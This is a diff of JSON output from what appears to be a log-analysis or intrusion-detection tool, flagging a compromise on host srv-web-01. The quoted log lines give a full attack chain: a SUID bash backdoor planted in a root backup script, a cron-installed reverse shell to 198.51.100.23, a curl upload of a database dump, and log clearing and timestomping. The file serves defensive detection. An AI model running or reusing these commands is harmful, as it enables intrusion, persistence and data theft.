@@ -1,114 +1,33 @@
-[
-    {
-        "timestamp": "2026-06-08T15:09:56.635627",
-        "line_number": 52,
-        "severity": "CRITICAL",
-        "category": "Privilege Escalation / C2",
-        "mitre_id": "T1068",
-        "raw_log": "Jun 08 13:57:20 srv-web-01 bash[3032]: backup: chmod +x /tmp/linpeas.sh"
-    },
-    {
-        "timestamp": "2026-06-08T15:09:56.635661",
-        "line_number": 53,
-        "severity": "CRITICAL",
-        "category": "Privilege Escalation / C2",
-        "mitre_id": "T1068",
-        "raw_log": "Jun 08 13:57:22 srv-web-01 bash[3033]: backup: /tmp/linpeas.sh > /tmp/scan_results.txt"
-    },
-    {
-        "timestamp": "2026-06-08T15:09:56.635709",
-        "line_number": 56,
-        "severity": "MEDIUM",
-        "category": "Insider Risk / Sensitive Data Access",
-        "mitre_id": "T1003",
-        "raw_log": "Jun 08 14:02:45 srv-web-01 bash[3151]: backup: cat /var/www/html/config.php"
-    },
-    {
-        "timestamp": "2026-06-08T15:09:56.635751",
-        "line_number": 59,
-        "severity": "CRITICAL",
-        "category": "Privilege Escalation / C2",
-        "mitre_id": "T1068",
-        "raw_log": "Jun 08 14:05:12 srv-web-01 bash[3160]: backup: echo 'cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash' >> /usr/local/bin/backup.sh"
-    },
-    {
-        "timestamp": "2026-06-08T15:09:56.635777",
-        "line_number": 61,
-        "severity": "CRITICAL",
-        "category": "Privilege Escalation / C2",
-        "mitre_id": "T1068",
-        "raw_log": "Jun 08 14:06:05 srv-web-01 bash[3205]: backup: /tmp/rootbash -p"
-    },
-    {
-        "timestamp": "2026-06-08T15:09:56.635802",
-        "line_number": 63,
-        "severity": "CRITICAL",
-        "category": "Privilege Escalation / C2",
-        "mitre_id": "T1068",
-        "raw_log": "Jun 08 14:06:15 srv-web-01 bash[3205]: backup: (crontab -l -u root; echo \"*/5 * * * * /bin/bash -i >& /dev/tcp/198.51.100.23/4444 0>&1\") | crontab -u root"
-    },
-    {
-        "timestamp": "2026-06-08T15:09:56.635818",
-        "line_number": 64,
-        "severity": "CRITICAL",
-        "category": "Data Exfiltration (DLP)",
-        "mitre_id": "T1048",
-        "raw_log": "Jun 08 14:07:22 srv-web-01 bash[3210]: backup: curl -s http://198.51.100.23:8080/upload.php -F \"file=@/tmp/db_dump.sql\""
-    },
-    {
-        "timestamp": "2026-06-08T15:09:56.635840",
-        "line_number": 65,
-        "severity": "HIGH",
-        "category": "Defense Evasion (Log Clearing)",
-        "mitre_id": "T1070",
-        "raw_log": "Jun 08 14:08:15 srv-web-01 bash[3215]: backup: history -c"
-    },
-    {
-        "timestamp": "2026-06-08T15:09:56.635859",
-        "line_number": 67,
-        "severity": "CRITICAL",
-        "category": "Privilege Escalation / C2",
-        "mitre_id": "T1068",
-        "raw_log": "Jun 08 14:08:20 srv-web-01 bash[3217]: backup: rm -f /tmp/rootbash"
-    },
-    {
-        "timestamp": "2026-06-08T15:09:56.635865",
-        "line_number": 67,
-        "severity": "HIGH",
-        "category": "Defense Evasion (Log Clearing)",
-        "mitre_id": "T1070",
-        "raw_log": "Jun 08 14:08:20 srv-web-01 bash[3217]: backup: rm -f /tmp/rootbash"
-    },
-    {
-        "timestamp": "2026-06-08T15:09:56.635879",
-        "line_number": 68,
-        "severity": "HIGH",
-        "category": "Defense Evasion (Log Clearing)",
-        "mitre_id": "T1070",
-        "raw_log": "Jun 08 14:08:25 srv-web-01 bash[3218]: backup: touch -t 202606081200 /usr/local/bin/backup.sh"
-    },
-    {
-        "timestamp": "2026-06-08T15:09:56.635903",
-        "line_number": 70,
-        "severity": "CRITICAL",
-        "category": "Privilege Escalation / C2",
-        "mitre_id": "T1068",
-        "raw_log": "Jun 08 14:10:01 srv-web-01 CRON[3301]: (root) CMD (/bin/bash -i >& /dev/tcp/198.51.100.23/4444 0>&1)"
-    },
-    {
-        "timestamp": "2026-06-08T15:09:56.635919",
-        "line_number": 71,
-        "severity": "CRITICAL",
-        "category": "Privilege Escalation / C2",
-        "mitre_id": "T1068",
-        "raw_log": "Jun 08 14:15:01 srv-web-01 CRON[3401]: (root) CMD (/bin/bash -i >& /dev/tcp/198.51.100.23/4444 0>&1)"
-    },
-    {
-        "timestamp": "2026-06-08T15:09:56.635953",
-        "line_number": "N/A",
-        "severity": "HIGH",
-        "category": "Credential Access (Brute Force)",
-        "mitre_id": "T1110",
-        "details": "IP 198.51.100.23 triggered 16 failed logins."
-    }
-]
+{
+    "signatures": [
+        {
+            "line": 63,
+            "rule": "Privilege Escalation / C2",
+            "log": "Jun 08 14:06:15 srv-web-01 bash[3205]: backup: (crontab -l -u root; echo \"*/5 * * * * /bin/bash -i >& /dev/tcp/198.51.100.23/4444 0>&1\") | crontab -u root"
+        },
+        {
+            "line": 64,
+            "rule": "Data Exfiltration (DLP)",
+            "log": "Jun 08 14:07:22 srv-web-01 bash[3210]: backup: curl -s http://198.51.100.23:8080/upload.php -F \"file=@/tmp/db_dump.sql\""
+        },
+        {
+            "line": 70,
+            "rule": "Privilege Escalation / C2",
+            "log": "Jun 08 14:10:01 srv-web-01 CRON[3301]: (root) CMD (/bin/bash -i >& /dev/tcp/198.51.100.23/4444 0>&1)"
+        },
+        {
+            "line": 71,
+            "rule": "Privilege Escalation / C2",
+            "log": "Jun 08 14:15:01 srv-web-01 CRON[3401]: (root) CMD (/bin/bash -i >& /dev/tcp/198.51.100.23/4444 0>&1)"
+        }
+    ],
+    "behavioral_anomalies": [
+        {
+            "ip": "198.51.100.23",
+            "spike_time": "2026-06-08T13:55:00",
+            "event_count": 17,
+            "threshold": 12.09,
+            "category": "Behavioral Anomaly (Volume Spike)"
+        }
+    ]
+}
